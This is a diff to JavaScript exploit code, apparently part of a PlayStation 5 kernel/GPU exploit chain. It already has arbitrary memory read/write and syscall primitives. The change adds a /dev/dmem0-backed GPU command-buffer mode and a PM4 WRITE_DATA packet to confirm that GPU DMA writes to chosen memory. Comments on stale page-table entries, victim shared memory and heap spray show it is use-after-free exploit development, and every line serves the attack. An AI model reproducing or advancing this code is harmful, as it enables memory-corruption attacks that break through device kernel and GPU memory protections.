@@ -74,12 +74,16 @@ var AGGR_PROBES_GPU = {
     // its socket). Order below: victim shm = 5, CMD shm = 6 (opened before the
     // victim fd is closed), /dev/gc = 5 after close(5), pipe = 7/8.
     // Every return is dumped as PROBE_CALL; fix the spec after the first run.
+    // In 'dmem_cmd' mode the CMD buffer is a /dev/dmem0 mapping instead (the
+    // shm block is skipped): dmem fd 5, pipe 8/9, /dev/gc 10.
+    var mode = s.mode || 'full';
+    var isDmem = (mode === 'dmem_cmd');
     var SHM_FD = (s.fd_shm  !== undefined) ? s.fd_shm  : 5;
     var CMD_FD = (s.fd_cmd  !== undefined) ? s.fd_cmd  : 8;   // measured: shm #2 landed on 8
-    var GC_FD  = (s.fd_gc   !== undefined) ? s.fd_gc   : 5;
-    var PIPE_R = (s.fd_pipe !== undefined) ? s.fd_pipe : 9;   // measured: 6/7/8 occupied
-    var PIPE_W = PIPE_R + 1;
-    var mode = s.mode || 'full';
+    var DMEM_FD = (s.fd_dmem !== undefined) ? s.fd_dmem : 8;  // measured: /dev/dmem0 -> 8
+    var GC_FD  = (s.fd_gc   !== undefined) ? s.fd_gc   : (isDmem ? 28 : 5); // measured: /dev/gc -> 28
+    var PIPE_R = (s.fd_pipe !== undefined) ? s.fd_pipe : (isDmem ? 5 : 9);   // measured: pipe -> 5/9
+    var PIPE_W = (s.fd_pipe_w !== undefined) ? s.fd_pipe_w : PIPE_R + 1;
 
     var lo = function (v) { return v % 4294967296; };
     var hi = function (v) { return Math.floor(v / 4294967296); };
@@ -89,7 +93,7 @@ var AGGR_PROBES_GPU = {
     // In 'dma' self-test mode the source page is a live shm mapping filled
     // with 0x5a: if the packet executes, DST reads back 0x5a. No stale PTE,
     // no free, no spray.
-    var isDma = (mode === 'dma');
+    var isDma = (mode === 'dma' || mode === 'pm4_write' || isDmem);
     var PAT = isDma ? 0x5a5a5a5a5a5a5a5an : 0x4141414141414141n;
     var PATBUF = A.malloc(0x1000);
     for (var pz = 0; pz < 0x1000; pz += 8) A.write64(PATBUF + pz, PAT);
@@ -102,6 +106,16 @@ var AGGR_PROBES_GPU = {
     if (s.ib_nop) {
       IB_DWORDS = 8;
       for (var nz = 0; nz < IB_DWORDS; nz++) A.write32(PM4 + nz * 4, 0x80000000);
+    } else if (mode === 'pm4_write') {
+      // WRITE_DATA (op 0x37), memory destination - the form the corpus
+      // executed on hardware: {hdr, ctrl=0x200 (dst_sel=2), addr_lo, addr_hi,
+      // value}, 5 dwords.
+      IB_DWORDS = 5;
+      A.write32(PM4 + 0x00, 0xC0033700);          // pm4_type3_header(0x37, 4)
+      A.write32(PM4 + 0x04, 0x00000200);          // dst_sel=2 (memory)
+      A.write32(PM4 + 0x08, lo(DST));
+      A.write32(PM4 + 0x0c, hi(DST));
+      A.write32(PM4 + 0x10, 0xdeadbeef);          // marker written by the GPU
     } else {
       // Header from the working builder in
       // ps5-freebsd-loader-main/source/gpu.c: it encodes count-1, not count:
@@ -136,6 +150,8 @@ var AGGR_PROBES_GPU = {
 
     var gcpath = A.malloc(16);
     A.write_string(gcpath, '/dev/gc');
+    var dmempath = A.malloc(16);
+    A.write_string(dmempath, '/dev/dmem0');
 
     // Poison pattern for DST: if the DMA never runs, DST still shows this.
     var EE = 0xeeeeeeeeeeeeeeeEn;
@@ -239,12 +255,20 @@ var AGGR_PROBES_GPU = {
       }
     }
 
-    // Command-buffer object: filled through the fd (write(2)), then mapped
-    // GPU-readable at CMD. Opened while the victim fd is still held -> fd 6.
-    pushC(A.syscall(S_shm_open, [1, 2, 0]));
-    pushC(A.syscall(S_ftruncate, [CMD_FD, 0x1000]));
-    pushC(A.syscall(S_write, [CMD_FD, PM4, IB_DWORDS * 4]));
-    pushC(A.syscall(S_mmap, [CMD, 0x1000, PROT_R | PROT_W | GPU_R, MAP_SHARED, CMD_FD, 0]));
+    // Command-buffer object. Default: shm filled through the fd (write(2)),
+    // then mapped GPU-readable at CMD (opened while the victim fd is still
+    // held -> fd 8). In 'dmem_cmd' mode: a /dev/dmem0 mapping instead - DMEM
+    // VAs are what the GPU's vmid page table actually covers, and the packet
+    // is written into it later through the pipe.
+    if (isDmem) {
+      pushC(A.syscall(S_open, [dmempath, 2, 0]));                 // /dev/dmem0 -> DMEM_FD
+      pushC(A.syscall(S_mmap, [CMD, 0x1000, PROT_R | PROT_W | GPU_R, MAP_SHARED, DMEM_FD, 0]));
+    } else {
+      pushC(A.syscall(S_shm_open, [1, 2, 0]));
+      pushC(A.syscall(S_ftruncate, [CMD_FD, 0x1000]));
+      pushC(A.syscall(S_write, [CMD_FD, PM4, IB_DWORDS * 4]));
+      pushC(A.syscall(S_mmap, [CMD, 0x1000, PROT_R | PROT_W | GPU_R, MAP_SHARED, CMD_FD, 0]));
+    }
 
     // Readback destination (anon, GPU-writable is a GUESS).
     pushC(A.syscall(S_mmap, [DST, SZ, PROT_R | PROT_W | GPU_R | GPU_W, MAP_ANON | MAP_PRIVATE, -1, 0]));
@@ -263,6 +287,11 @@ var AGGR_PROBES_GPU = {
       for (var poff = 0; poff < SZ; poff += 0x1000) {
         pushC(A.syscall(S_write, [PIPE_W, EEBUF, 0x1000]));
         pushC(A.syscall(S_read, [PIPE_R, DST + poff, 0x1000]));
+      }
+      if (isDmem) {
+        // Copy the PM4 packet into the DMEM-backed CMD mapping via the pipe.
+        pushC(A.syscall(S_write, [PIPE_W, PM4, IB_DWORDS * 4]));
+        pushC(A.syscall(S_read, [PIPE_R, CMD, IB_DWORDS * 4]));
       }
 
       pushC(A.syscall(S_open, [gcpath, 2, 0]));                 // /dev/gc -> GC_FD
